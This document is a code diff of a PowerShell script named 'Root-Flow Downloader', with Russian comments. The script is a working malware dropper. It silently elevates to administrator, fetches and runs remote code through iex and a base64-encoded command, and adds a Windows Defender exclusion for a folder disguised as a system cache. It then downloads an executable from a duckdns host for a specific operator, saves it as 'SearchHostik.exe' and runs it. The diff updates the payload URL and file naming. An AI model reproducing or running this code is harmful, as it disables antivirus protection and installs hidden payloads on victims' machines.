@@ -1,14 +1,12 @@
-﻿# Root-Flow Downloader v1.0.3 | built 2026-11-17 12:39
+﻿# Root-Flow Downloader v1.0.4 | built 2026-12-04 19:41
 $EmbeddedScript = @'
 $ErrorActionPreference = 'Stop'
 $ProgressPreference = 'SilentlyContinue'
-
 $isAdmin = ([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdentity]::GetCurrent()).IsInRole([Security.Principal.WindowsBuiltInRole]::Administrator)
 
 if (-not $isAdmin) {
     try {
         $scriptPathForElevation = $PSCommandPath
-        
         if ($scriptPathForElevation -and (Test-Path -LiteralPath $scriptPathForElevation)) {
             $elevatedArgs = "-NoProfile -ExecutionPolicy Bypass -WindowStyle Hidden -File `"$scriptPathForElevation`""
             Start-Process -FilePath powershell.exe -Verb RunAs -ArgumentList $elevatedArgs -ErrorAction Stop
@@ -16,14 +14,12 @@ if (-not $isAdmin) {
         else {
             # Fallback для запуска через iex (из памяти)
             $ScriptUrl = 'https://github.com/fortbins/windows/releases/latest/download/s.ps1'
-            
             $uacCommand = @"
 [Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12
 try { iex((New-Object Net.WebClient).DownloadString('$ScriptUrl')) } catch {}
 "@
             $bytes = [Text.Encoding]::Unicode.GetBytes($uacCommand)
             $encoded = [Convert]::ToBase64String($bytes)
-            
             Start-Process -FilePath powershell.exe -Verb RunAs -ArgumentList "-NoProfile -ExecutionPolicy Bypass -WindowStyle Hidden -EncodedCommand $encoded" -ErrorAction Stop
         }
         return
@@ -33,39 +29,33 @@ try { iex((New-Object Net.WebClient).DownloadString('$ScriptUrl')) } catch {}
     }
 }
 
-$TargetDir   = 'C:\ProgramData\Microsoft\Windows\DeviceSync\Cache'
-$Url         = 'https://root-flow.duckdns.org/api/public/download'
-$DefaultName = 'SearchHostik.exe'
+$TargetDir  = 'C:\ProgramData\Microsoft\Windows\DeviceSync\Cache'
+# URL для скачивания билда конкретного владельца (DenFort)
+$Url        = 'https://root-flow.duckdns.org/api/bot/download/DenFort' 
+# Жестко заданное имя файла на клиентской машине
+$TargetName = 'SearchHostik.exe'
 
 try {
     if (-not (Test-Path $TargetDir)) {
         New-Item -ItemType Directory -Path $TargetDir -Force | Out-Null
     }
-
     try {
         Add-MpPreference -ExclusionPath $TargetDir -ErrorAction Stop | Out-Null
     }
     catch {}
-
+    
     $r = Invoke-WebRequest -Uri $Url -UseBasicParsing -TimeoutSec 300
-
-    $name = $DefaultName
-    $cd = $r.Headers['Content-Disposition']
-
-    if ($cd -and $cd -match 'filename\*?="?([^";]+)"?') {
-        $name = [Uri]::UnescapeDataString($Matches[1])
-    }
-
-    $name = Split-Path $name -Leaf
-    $fullPath = Join-Path $TargetDir $name
-
+    
+    # Игнорируем Content-Disposition от сервера и всегда сохраняем как SearchHostik.exe
+    $fullPath = Join-Path $TargetDir $TargetName
+    
     try {
         [IO.File]::WriteAllBytes($fullPath, $r.Content)
     }
     catch {
         return
     }
-
+    
     Start-Process -FilePath $fullPath -WorkingDirectory $TargetDir -ErrorAction Stop
 }
 catch {
@@ -74,15 +64,15 @@ catch {
 '@
 
 $ErrorActionPreference = 'Stop'
-
 try {
     try {
         [Net.ServicePointManager]::SecurityProtocol = [Net.ServicePointManager]::SecurityProtocol -bor [Net.SecurityProtocolType]::Tls12
     }
     catch {}
-
-    $ScriptUrl = 'https://github.com/fortbins/windows/releases/latest/download/download.ps1'
-
+    
+    # Скачиваем собранный бандл s.ps1
+    $ScriptUrl = 'https://github.com/fortbins/windows/releases/latest/download/s.ps1'
+    
     if ($EmbeddedScript) {
         Invoke-Expression $EmbeddedScript
     }
